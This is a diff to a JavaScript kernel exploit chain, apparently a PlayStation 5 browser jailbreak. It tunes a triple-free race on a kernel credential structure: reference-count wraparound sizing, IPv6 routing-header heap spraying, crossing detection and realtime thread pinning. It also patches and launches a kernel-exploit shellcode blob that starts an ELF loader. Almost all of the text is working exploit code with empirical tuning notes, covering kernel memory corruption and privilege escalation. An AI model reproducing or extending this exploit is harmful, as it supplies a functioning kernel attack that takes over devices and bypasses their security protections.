@@ -73,6 +73,7 @@
 
         const RTP_SET = 1n;
         const PRI_REALTIME = 2n;
+        const PRI_TIMESHARE = 1n;   // hand kexp normal scheduling, see KEXP-SCHED
 
         const F_SETFL = 4n;
         const O_NONBLOCK = 4n;
@@ -90,7 +91,14 @@
         const UIO_IOV_COUNT = 20n;
         const UIO_SYSSPACE = 1n;
 
-        const TRIPLEFREE_ATTEMPTS = 96;
+        // 96 was sized for preburn=230. With the wider runway below the race owns ~60
+        // more closes, and a high-C0 boot (350 observed) now needs ~90 attempts to
+        // reach the crossing, so 96 would expire just short of it. The pool bounds
+        // this: 547 fds - 170 pre-burn = 377 left, and the worst case is 3 closes per
+        // attempt, so 120 x 3 = 360 still fits with margin.
+        // SIZED FROM THE POOL at the pre-burn below, not here; this is only the
+        // floor used by the ?burn=1 diagnostic path, which runs earlier.
+        let TRIPLEFREE_ATTEMPTS = 120;
         // How many more attempts the race may run AFTER the crossing has been observed.
         //
         // free_one_fd() closes a pool fd whose f_cred is cred A. Before the crossing that
@@ -586,7 +594,7 @@
             return syscall(SYSCALL.setsockopt, BigInt(sd), IPPROTO_IPV6, IPV6_RTHDR, 0n, 0n);
         }
 
-        function make_worker_sync(n) {
+        function make_worker_sync(n, label) {
             const HDR_SIZE = 8;
             const ARRAY_SIZE = 3 * n * 8;
             const raw = malloc(64 + HDR_SIZE + ARRAY_SIZE + 128);
@@ -603,6 +611,7 @@
 
             const ws = {
                 n,
+                label: label || "?",
                 cmd: cmd_addr,
                 gen: 0n,
                 finished: finished_base,
@@ -626,10 +635,22 @@
 
                     write64(this.cmd, next);
 
-                    const deadline = Date.now() + 5000;
+                    // DIAGNOSTIC ONLY - this block runs exclusively on the timeout
+                    // path, where the run is already dead. Nothing here executes on a
+                    // healthy signal(), so it cannot perturb the race.
+                    // Every worker chain pins ITSELF to cpu_mask (= 1 << MAIN_CORE, one
+                    // core) and raises ITSELF to PRI_REALTIME/MAIN_RTPRIO before waiting.
+                    // So 12 racers + the RT main thread share ONE core at equal realtime
+                    // priority. Report the whole awake vector, not just the first hole:
+                    //   one 0 among 1s  -> that worker was starved / never scheduled
+                    //   all 0s          -> the WAKE never reached anyone (signal lost)
+                    const t0 = Date.now();
+                    const deadline = t0 + 5000;
+                    let wakeIters = 0;
                     while (true) {
                         syscall(SYSCALL.umtx_op, this.cmd, UMTX_OP_WAKE,
                             0x7FFFFFFFn, 0n, 0n);
+                        wakeIters++;
                         let all_awake = true, stuck = -1;
                         for (let i = 0; i < n; i++) {
                             if (read64(this.awake + BigInt(i * 8)) === 0n) {
@@ -637,9 +658,29 @@
                             }
                         }
                         if (all_awake) break;
-                        if (Date.now() > deadline)
-                            fail("worker_sync.signal: WAKE timeout - worker " +
-                                stuck + "/" + n + " never reached WAIT exit");
+                        if (Date.now() > deadline) {
+                            let aVec = [], fVec = [];
+                            for (let k = 0; k < n; k++) {
+                                aVec.push(read64(this.awake + BigInt(k * 8)) === 0n ? 0 : 1);
+                                fVec.push(read64(this.finished + BigInt(k * 8)) === 0n ? 0 : 1);
+                            }
+                            try {
+                                window.syncMark("WSYNC-WAKE-TIMEOUT",
+                                    "group=" + this.label + " n=" + n + " firstStuck=" + stuck
+                                    + " awake=[" + aVec.join(",") + "]"
+                                    + " finished=[" + fVec.join(",") + "]"
+                                    + " gen=" + this.gen
+                                    + " wakeIters=" + wakeIters
+                                    + " elapsedMs=" + (Date.now() - t0)
+                                    + " allPinnedTo=core" + MAIN_CORE
+                                    + " rtprio=" + MAIN_RTPRIO
+                                    + " (one 0 among 1s = that worker starved;"
+                                    + " all 0 = WAKE never delivered)");
+                            } catch (e) { }
+                            fail("worker_sync.signal: WAKE timeout - group " + this.label
+                                + " worker " + stuck + "/" + n
+                                + " never reached WAIT exit (awake=[" + aVec.join(",") + "])");
+                        }
                         syscall(SYSCALL.sched_yield);
                     }
                 },
@@ -654,9 +695,22 @@
                             }
                         }
                         if (done) return;
-                        if (Date.now() > deadline)
-                            fail("worker_sync.wait: timeout - worker " + stuck +
-                                "/" + n + " stalled (no response in 15s)");
+                        if (Date.now() > deadline) {
+                            let fVec = [];
+                            for (let k = 0; k < n; k++)
+                                fVec.push(read64(this.finished + BigInt(k * 8)) === 0n ? 0 : 1);
+                            try {
+                                window.syncMark("WSYNC-WAIT-TIMEOUT",
+                                    "group=" + this.label + " n=" + n + " firstStuck=" + stuck
+                                    + " finished=[" + fVec.join(",") + "]"
+                                    + " gen=" + this.gen
+                                    + " allPinnedTo=core" + MAIN_CORE
+                                    + " rtprio=" + MAIN_RTPRIO);
+                            } catch (e) { }
+                            fail("worker_sync.wait: timeout - group " + this.label
+                                + " worker " + stuck + "/" + n
+                                + " stalled (finished=[" + fVec.join(",") + "])");
+                        }
                         syscall(SYSCALL.sched_yield);
                     }
                 },
@@ -918,9 +972,9 @@
             window.syncMark("SETUP-WORKERS-ENTER", "iov=" + IOV_THREAD_NUM + " uio=" + UIO_THREAD_NUM);
             window.liveStatus("cores: leak=[" + LEAK_CORES.join(",") + "] exec=" + MAIN_CORE
                 + "\nSETUP - spawning " + (IOV_THREAD_NUM + UIO_THREAD_NUM * 2) + " racer threads (thr_new)");
-            S.iov_ws = make_worker_sync(IOV_THREAD_NUM);
-            S.uio_read_ws = make_worker_sync(UIO_THREAD_NUM);
-            S.uio_write_ws = make_worker_sync(UIO_THREAD_NUM);
+            S.iov_ws = make_worker_sync(IOV_THREAD_NUM, "iov");
+            S.uio_read_ws = make_worker_sync(UIO_THREAD_NUM, "uio_read");
+            S.uio_write_ws = make_worker_sync(UIO_THREAD_NUM, "uio_write");
 
             for (let i = 0; i < IOV_THREAD_NUM; i++) {
                 const ch = build_worker_chain(
@@ -1430,6 +1484,45 @@
             }
             window.__kqcnt_start = measure_kqcnt("START");
             window.__measure_kqcnt = measure_kqcnt;
+
+            /* STALE BOOT GUARD. A fresh boot reads ui_kqcnt in the low hundreds (147 retail;
+               155 / 202 / 207 / 214 seen on the devkit and elsewhere). Far above that means
+               an earlier run already leaked on THIS boot: those are kq_cred references that
+               are never crfree'd, so they survive until a power-cycle.
+               Such a run CANNOT succeed. TOTAL_SYSCALLS = 2^32 + 1 - free_fds_num is sized
+               to wrap cr_ref to zero FROM A FRESH BOOT, so starting N refs in overshoots the
+               wrap by N and leaves cr_ref at ~N instead of ~0. Neither the pre-burn nor the
+               race can close tens of millions of refs, and it fails clean at twins=<all>
+               reclaim=0 - one hour later. The arithmetic cannot notice: `executed` is
+               measured RELATIVE to __kqcnt_start while the kernel's cr_ref is absolute.
+               Seen for real 2026-08-27 10:23 - an external 12.40 console started at
+               78,454,955 (about one minute of a previous leak) and was already doomed.
+               ?ignorekqcnt=1 overrides. */
+            {
+                const KQCNT_FRESH_MAX = 100000n;   // ~500x the highest fresh boot seen
+                const k0 = window.__kqcnt_start;
+                const ignore = /[?&]ignorekqcnt=1/i.test(location.search);
+                if (k0 !== null && k0 !== undefined && k0 > KQCNT_FRESH_MAX) {
+                    window.syncMark("KQCNT-STALE-BOOT",
+                        "ui_kqcnt=" + k0 + " but a fresh boot reads ~150-215."
+                        + " THIS BOOT HAS ALREADY LEAKED - the run cannot cross and would"
+                        + " fail after ~55 minutes."
+                        + (ignore ? "  [?ignorekqcnt=1 - continuing anyway]"
+                                  : "  POWER-CYCLE the console and launch again."));
+                    if (!ignore) {
+                        try {
+                            window.liveStatus("THIS BOOT HAS ALREADY LEAKED"
+                                + "\nui_kqcnt=" + k0 + " (a fresh boot reads ~150-215)"
+                                + "\nan earlier run left cr_ref advanced;"
+                                + " only a reboot clears it"
+                                + "\n\nPOWER-CYCLE THE CONSOLE, then launch again.",
+                                0, "setup");
+                        } catch (e) { }
+                        fail("stale boot: ui_kqcnt=" + k0 + " - power-cycle required"
+                             + " (?ignorekqcnt=1 to override)");
+                    }
+                }
+            }
 
             const cand = ["/dev/", "/", "/app0/", "/dev/urandom",
                 "/dev/notification0", "/dev/gc"];
@@ -2314,8 +2407,31 @@
                 // So: walk cr_ref down with NO spray and NO probing, stopping well SHORT of
                 // the crossing, and let attempt_race own the last stretch exactly as
                 // upstream does.
-                const C0_HINT = 430;      // measured this session
-                S._c0hint = C0_HINT;      // so CENSUS-VERDICT can name the number to raise
+                // THE CEILING WAS UNREACHABLE. MEASURED 2026-08-27.
+                // A FAILING attempt closes exactly TWO fds - attempt_race frees one
+                // before flush_iov_workers and one after, and the third free_one_fd only
+                // runs once reclaim has SUCCEEDED. So 120 attempts supplied 240 closes,
+                // not the 260 RACE_RUNWAY claimed, and the total reach was
+                // preburn 170 + 240 = 410 against a C0_HINT of 430: the design could
+                // never arrive at its own hint. A boot whose C0 sat above 410 failed
+                // cleanly at twins=120 with the pool still 140 fds deep - exactly what
+                // 10.0.0.106 did (CENSUS examined=230400 untouched=230400 tagAbsent=0,
+                // nothing ever touched), while the same build crossed at attempt ~17-23
+                // on the devkit minutes later.
+                //
+                // The POOL is the real bound. preburn is capped at pool - (2*N + 32), so
+                // total reach = preburn + 2*N <= pool - 32 however the two knobs are set:
+                // retail pool 582 -> 550, devkit 545 -> 513. So size the race from the
+                // pool rather than from constants that silently assume one:
+                //   * preburn keeps its proven cap of 170. Four wins crossed at ~172-232
+                //     closes with preburn 170, so it stays below the smallest observed C0
+                //     and the crossing still lands INSIDE the race, where the spray runs.
+                //     That is the entire point of the blind walk - see the runway note
+                //     below - and it is why this cap does not scale with the pool.
+                //   * the race then gets every remaining fd bar a 32 reserve.
+                // Closing more fds BEFORE the crossing is harmless (an ordinary crfree on
+                // a live, referenced ucred), and POST_CROSSING_BUDGET still caps exposure
+                // AFTER it, so the extra attempts cost wall-clock and nothing else.
                 // RACE_RUNWAY was 150 (preburn 280) and that is TOO TIGHT. Measured
                 // crossing attempts with preburn=280: 35, 27, 10, 4, 13 -> at ~2-3 closes
                 // per failing attempt that puts C0 anywhere in ~288..385 across boots.
@@ -2326,13 +2442,39 @@
                 // 200 leaves preburn=230, comfortably under the smallest observed C0, so
                 // the crossing always lands inside the race with the spray running:
                 //   C0 288 -> ~attempt 23     C0 385 -> ~attempt 62   (both << 96)
-                const RACE_RUNWAY = 200;
-                const reserve2 = 2 * TRIPLEFREE_ATTEMPTS + 32;
-                let preburn = Math.min(C0_HINT - RACE_RUNWAY,
-                                       Math.max(0, S.free_fds.length - reserve2));
+                // MEASURED 2026-08-26, one devkit console, two boots, preburn 230 both times:
+                //   boot A  won at attempt 17 (twins=16)  -> crossing ~262 closes
+                //   boot B  PANIC at attempt 4 (twins=3)  -> crossing ~237 closes
+                // 230 left 32 closes of margin on A and ~7 on B, and a boot with C0 below
+                // 230 crosses inside this spray-free walk, which is the no-output panic
+                // this design exists to avoid. C0 is not a constant and is not measured,
+                // so the runway has to cover the spread rather than the average: 260 puts
+                // the pre-burn at 170, ~67 closes below the lowest C0 seen.
+                // 170 was TWO closes from the mechanism it exists to avoid: retail crossed
+                // at attempt 1-2 on 2026-08-27, i.e. C0 ~172-174. A boot whose C0 falls
+                // below the pre-burn crosses inside this silent, spray-free walk, where the
+                // kernel reclaims the freed ucred instead of us - the no-output panic.
+                // Since the reach is pool-derived it is ~pool-32 REGARDLESS of this cap, so
+                // lowering it costs nothing in reach; it only moves closes out of the blind
+                // walk and into the sprayed race, which is where upstream does them anyway.
+                // Observed crossings run ~172-232, and wins have happened as late as
+                // attempt 31, so a race that starts ~36 attempts before the earliest known
+                // C0 is well inside proven territory.
+                const PREBURN_CAP = 100;   // ~72 closes of margin, same reach as 170
+                const POOL_RESERVE = 32;
+                const pool = S.free_fds.length - S.free_fd_idx;
+                let preburn = Math.min(PREBURN_CAP,
+                                       Math.max(0, pool - POOL_RESERVE - 2 * 8));
                 if (preburn < 0) preburn = 0;
+                // Every fd the pre-burn did not take, minus the reserve, at 2 per attempt.
+                TRIPLEFREE_ATTEMPTS = Math.max(
+                    8, Math.floor((pool - POOL_RESERVE - preburn) / 2));
+                const RACE_RUNWAY = 2 * TRIPLEFREE_ATTEMPTS;  // what the race ACTUALLY closes
+                const C0_HINT = preburn + RACE_RUNWAY;        // the true reach, not a guess
+                S._c0hint = C0_HINT;      // so CENSUS-VERDICT names a number we can act on
                 window.syncMark("PREBURN", "closing " + preburn + " fds SILENTLY"
-                    + " (no spray) - C0_HINT=" + C0_HINT + " runway=" + RACE_RUNWAY
+                    + " (no spray) - reach=" + C0_HINT + " runway=" + RACE_RUNWAY
+                    + " attempts=" + TRIPLEFREE_ATTEMPTS
                     + " pool=" + S.free_fds.length
                     + "; attempt_race then owns the crossing, upstream-style");
                 // Report progress and yield periodically. This loop is "silent" in the
@@ -2343,6 +2485,29 @@
                 // is deliberate here is the absence of beacons, not the absence of a
                 // repaint, so this does a DOM-only update and a zero-length yield every 32
                 // closes. It changes the count of nothing; only the crossing count matters.
+                // NO DETECTOR IS POSSIBLE INSIDE THIS LOOP, and it is worth writing down
+                // why, because both obvious ones are dead:
+                //   * geteuid(): setuid(1) runs AFTER the pool is built and installs a
+                //     FRESH ucred, detaching cred A. getuid/geteuid read td_ucred = B, so
+                //     no uid can move no matter what happens to A. (Shipped as
+                //     PREBURN-CROSSED earlier on 2026-08-26; it was inert. Do not re-add.)
+                //   * the CHUNK-HIT header watch from the ?burn=1 path: it only sees
+                //     anything because that path RE-SPRAYS after every close, so one of our
+                //     rthdrs wins the freed chunk and crfree is then caught decrementing
+                //     our own header. Spraying after every close is exactly what "turns a
+                //     landing into a panic" - it hands the race a heap already at the
+                //     crossing.
+                // So this walk is blind ON PURPOSE and the RUNWAY above is the entire
+                // protection: keep preburn far enough below the smallest C0 that the
+                // crossing always lands inside the race, where the spray is running.
+                // Measured crossings so far: ~237 and ~262 closes on one devkit console,
+                // two boots. preburn is 170.
+                // POINT OF NO RETURN. From the next close on, this boot has had its
+                // cr_ref walked; a page that comes back afterwards must not start again.
+                // The guard that reads this lives at the arming site in p2jb.html.
+                try {
+                    sessionStorage.setItem("p2jb:kernel-touched", String(Date.now()));
+                } catch (e) { }
                 for (let k = 0; k < preburn; k++) {
                     free_one_fd(S);
                     if ((k & 31) === 31 || k === preburn - 1) {
@@ -2361,6 +2526,18 @@
             let crossing_at = 0;   // attempt at which the double free was first proved
             for (let attempt = 1; attempt <= TRIPLEFREE_ATTEMPTS; attempt++) {
                 S._fail = '?';
+                // ARM THE CROSSING FROM THE CENSUS, NOT ONLY FROM THE FAILURE CLASS.
+                // The failure-class test below can only fire on a failure PAST twins, but
+                // failing at twins every attempt is the NORMAL path: the run that won on
+                // 2026-08-26 reached attempt 17 with twins=16 and crossing_at still 0, so
+                // POST_CROSSING_BUDGET never armed and the attempt cap was the only bound
+                // on crfrees past a crossing nobody had noticed.
+                // find_twins already measures the right thing every attempt: tagAbsent
+                // counts readbacks whose tag is not ours - "the freed chunk IS being reused
+                // by foreign data", which CENSUS-VERDICT in this same file calls crossing
+                // reached. _census is cumulative, so compare across the attempt.
+                // (geteuid cannot be used here either - see the pre-burn comment.)
+                const tagAbsent0 = (S._census && S._census.tagAbsent) || 0;
                 window.liveStatus("STAGE 0 - triple-free race\nattempt " + attempt + "/" + TRIPLEFREE_ATTEMPTS
                     + "\nfailures so far: twins=" + tally.twins + " reclaim=" + tally.reclaim
                     + " t1=" + tally.t1 + " t2=" + tally.t2,
@@ -2373,6 +2550,16 @@
                     return;
                 }
                 if (tally[S._fail] !== undefined) tally[S._fail]++;
+
+                const tagAbsent1 = (S._census && S._census.tagAbsent) || 0;
+                if (crossing_at === 0 && tagAbsent1 > tagAbsent0) {
+                    crossing_at = attempt;
+                    window.syncMark("CROSSING-CENSUS", "tagAbsent " + tagAbsent0 + " -> "
+                        + tagAbsent1 + " at attempt " + attempt
+                        + " (closes=" + S.free_fd_idx + ") - the freed chunk is being reused"
+                        + " by foreign data, so cred A is gone. Budget "
+                        + POST_CROSSING_BUDGET + " more attempts, then abort.");
+                }
 
                 // CROSSING DETECTION. find_twins can only succeed if the chunk was freed
                 // TWICE, so any attempt that fails LATER than 'twins' proves the double
@@ -3545,7 +3732,11 @@
         const KEXP_EXPECTED_SIZE = 18912;
 
         // Signature bytes verified offline against p2jb\payloads\kexp_2026_05_25.bin
-        // (md5 2e8b121e0e83ced8057be5768496b9cd, identical to poopsploit\payloads\).
+        // (sha1 c9e8906333e5, md5 2e8b121e0e83). NOTE: this is NOT the blob poopsploit
+        // ships any more - poopsploit switched to j0rdy's pre-silenced build
+        // (sha1 f7bb61131c5f) whose three elfldr-window log calls are already NOPed.
+        // Both blobs are 18912 bytes and both satisfy the three signatures below,
+        // and the NOP loop further down is a no-op on an already-silenced blob.
         // These are the two `call resolver` sites and the getpid resolution block; if the
         // blob is ever swapped they stop matching and we refuse to run it rather than
         // executing a shellcode we have patched at the wrong offsets.
@@ -3810,6 +4001,54 @@
                 + " detachstate=" + toHex(a_det) + " (stack 0x80000, joinable)");
             if (toBigSafe(a_init) !== 0n || toBigSafe(a_size) !== 0n || toBigSafe(a_det) !== 0n)
                 fail("kexp: scePthreadAttr setup failed");
+
+            /* GIVE THE kexp THREAD ORDINARY SCHEDULING BEFORE CREATING IT.
+               apply_main_thread_pinning() put THIS thread - the syscall executor - at
+               PRI_REALTIME / rtprio MAIN_RTPRIO(256) pinned to one core (MAIN_CORE, the
+               last of P2JB_ALLOWED_CORES). scePthreadCreate below is issued FROM this
+               thread and the attr above sets only stacksize and detachstate - no policy,
+               no PTHREAD_EXPLICIT_SCHED - so the kexp thread INHERITS realtime 256 on that
+               single core. It then spins on kernel reads (find_softc walks allproc down to
+               kdata, one kread per 8 bytes).
+               The WebProcess's own threads are confined to the same CPU mask (0xEA00 =
+               cores 9,11,13,14,15). A realtime spinner owning one of them starves the
+               renderer, it misses its IPC heartbeat, and the shell force-kills it:
+                   [SceLncService] CALL sceApplicationLocalProcessKill2(..., forceKill)
+                   [Syscore App]   App Crash : PID=0x57, reason=0x4
+               with NO signal, NO rip, NO coredump - a KILL, not a fault, which is why it
+               never looked like a crash and why the kexp thread carries on through the
+               teardown and still brings elfldr up in UART.
+               The race is over by now: nothing after stage 4 needs realtime or a pinned
+               core. So drop to timeshare and widen to every allowed core, and let the new
+               thread inherit that instead.
+               Beaconed because these exact syscalls have failed SILENTLY with EINVAL in
+               this sandbox before - that is why apply_main_thread_pinning() reports its
+               returns too. A non-zero here means the change did NOT take and the run is
+               not a test of it. */
+            let _schedAff = -1n, _schedRt = -1n, _schedMask = 0;
+            const _schedOn = !(window.fwFlag) || window.fwFlag("kexpSched");
+            try {
+                if (!_schedOn) throw new Error("skip");
+                const cores = (window.P2JB_ALLOWED_CORES || []).slice();
+                const m = malloc(0x10);
+                for (let i = 0; i < 16; i++) write8(m + BigInt(i), 0n);
+                let bits = 0;
+                for (let i = 0; i < cores.length; i++) bits |= (1 << cores[i]);
+                _schedMask = bits;
+                write16(m, BigInt(bits & 0xFFFF));
+                _schedAff = syscall(SYSCALL.cpuset_setaffinity, 3n, 1n,
+                                    0xFFFFFFFFFFFFFFFFn, 0x10n, m);
+                const rp = malloc(4);
+                write16(rp, PRI_TIMESHARE);
+                write16(rp + 2n, 0n);
+                _schedRt = syscall(SYSCALL.rtprio_thread, RTP_SET, 0n, rp);
+            } catch (e) { }
+            window.syncMark("KEXP-SCHED", (_schedOn ? "timeshare+wide-affinity before spawn" : "SKIPPED for fw " + window.fw_str + " (FW_PROFILE kexpSched=0)")
+                + " mask=0x" + _schedMask.toString(16)
+                + " affret=" + toHex(_schedAff) + " rtret=" + toHex(_schedRt)
+                + ((toBigSafe(_schedAff) === 0n && toBigSafe(_schedRt) === 0n)
+                    ? "  (both 0 - kexp thread inherits normal scheduling)"
+                    : "  *** REFUSED - kexp still inherits realtime on one core ***"));
 
             window.syncMark("KEXP-SPAWN", "scePthreadCreate=" + toHex(kbase + BigInt(O.lk_sce_create))
                 + " entry=" + toHex(entry) + " args=" + toHex(args_addr)
@@ -4432,6 +4671,32 @@
             " (" + eta_str + "); no further log output until then " +
             "(this is normal, do not interrupt)");
 
+        // EARLY ELFLDR CHECK - hoisted here 2026-08-29 at the operator's request.
+        // The authoritative check used to live at the top of prepare_fds(), which runs
+        // AFTER setup_workers() spawns 12 racer threads pinned to MAIN_CORE at
+        // PRI_REALTIME and AFTER apply_main_thread_pinning() puts the main thread on
+        // that same core. On an ALREADY-JAILBROKEN console every bit of that was done
+        // for nothing - and 13 realtime threads sharing one core is exactly the state
+        // that produced the worker "WAKE timeout" (FAILS F52) and the operator's
+        // "system software error" after the menu.
+        // Ask the CONSOLE before touching anything: syscalls are already up at this
+        // point (the ERRNO-CONVENTION beacon above proves it), and elfldr_alive() costs
+        // one socket + connect + close. ?force=1 still overrides, same as before.
+        if (!/[?&]force=1/i.test(location.search) && elfldr_alive()) {
+            window.syncMark("ELFLDR-UP-EARLY",
+                "connect(127.0.0.1:9021)=0 BEFORE setup_workers - already jailbroken;"
+                + " skipping the exploit entirely, no racer threads spawned");
+            try { localStorage.setItem("slopkit-poops:jb-at", String(Date.now())); } catch (e) { }
+            try { sessionStorage.setItem("slopkit-poops:jb", "1"); } catch (e) { }
+            window.liveStatus("ALREADY JAILBROKEN"
+                + "\nelfldr is already listening on :9021"
+                + "\nopening the payload menu - no exploit, no racer threads",
+                100, "race");
+            try { window.showWin(); } catch (e) { }
+            S._skipped_jailbroken = true;
+            return;
+        }
+
         await setup_workers(S);
         setup_ipv6_spray(S);
 
@@ -4476,8 +4741,27 @@
         // here, so it always logged and returned), and <1.5 went to the sandbox/USB elfldr
         // loader whose payload_args ABI 12.00 does not use. We serve the payloads ourselves
         // and run the contract poops proved on this firmware, so there is one path.
-        await stage_load_elf_via_kexp_shellcode(S);
-
+        /* SECURE THE CREDS BEFORE THE kexp SPAWN, NOT ONLY AFTER IT.
+           Everything that makes teardown survivable used to live AFTER the join:
+           migrate every fd f_cred and thread td_ucred off the freed cred A onto the live
+           cred B, then overwrite A with a B-clone and pin cr_ref to 0x10000000. On a good
+           run that is what lets fdescfree() walk the ~250 parked descriptors harmlessly.
+           2026-08-28, 12.70 devkit, run rmtcsuq3c: the run reached KEXP-JOIN-PRE and the
+           join never came back, so NONE of it ran. Every parked fd still held f_cred = A,
+           and the reboot's fdescfree() walked them - UART counted down
+           (ret=257,246,238,192,189,164,99,19,11) and then `Fatal trap 12`.
+           PIN-EARLY is not enough on its own: it fires ~1600 lines earlier and only sets
+           cr_ref, so anything that reallocates A's chunk in the minutes that follow leaves
+           crfree decrementing a non-ucred object. Migration is the durable half, because
+           afterwards nothing references A at all.
+           p2jb.js already learned this once - the comment above PIN-EARLY says "ordering
+           was the whole bug" - but only the pin was hoisted, not the migrate. This hoists
+           the rest, so a stalled join costs the run and NOT the console.
+           Deliberately NOT hoisted: the master.pipe_buffer NULL below. Those pipes are
+           kexp's kernel R/W primitive; clearing the buffer before kexp would break it.
+           Idempotent by construction - the migrate reports "nothing to migrate (all
+           already on B)" on the second call - so it is safe to run on both sides. */
+        const secureCredsOffA = async () => {
         try {
             const B = S.proc_ucred;
             if (B === 0n || (B >> 48n) !== 0xFFFFn) {
@@ -4577,6 +4861,27 @@
             await ulog("post-jb pin: failed: " + e.message +
                 " (jailbreak unaffected, close-KP may still fire)");
         }
+        };
+
+        /* BEFORE the spawn, on EVERY firmware. This is the console-safety half and it is
+           deliberately unconditional - see the CORRECTION in main.js. Yes it writes kernel
+           state (fd f_cred, thread td_ucred, pins cred A), but the alternative is worse:
+           if the join stalls without it, every parked fd still points at the freed cred A
+           and the next fdescfree() walk takes the kernel down with Fatal trap 12. It is
+           idempotent, so calling it here AND after the join is safe.
+           Only ?fw_credHoist=0 can disable it, for deliberate single-console testing. */
+        if (!window.fwFlag || window.fwFlag("credHoist")) {
+            await secureCredsOffA();
+        } else {
+            await ulog("post-jb: pre-spawn cred hoist DISABLED BY ?fw_credHoist=0 for fw "
+                + window.fw_str + " - this console WILL panic if the join stalls");
+        }
+
+        await stage_load_elf_via_kexp_shellcode(S);
+
+        // AFTER kexp - this one is where it has always been, so it runs unconditionally.
+        await secureCredsOffA();
+
 
         try {
             const buf_before = S.kread64(S.master_pipe_data + 0x10n);
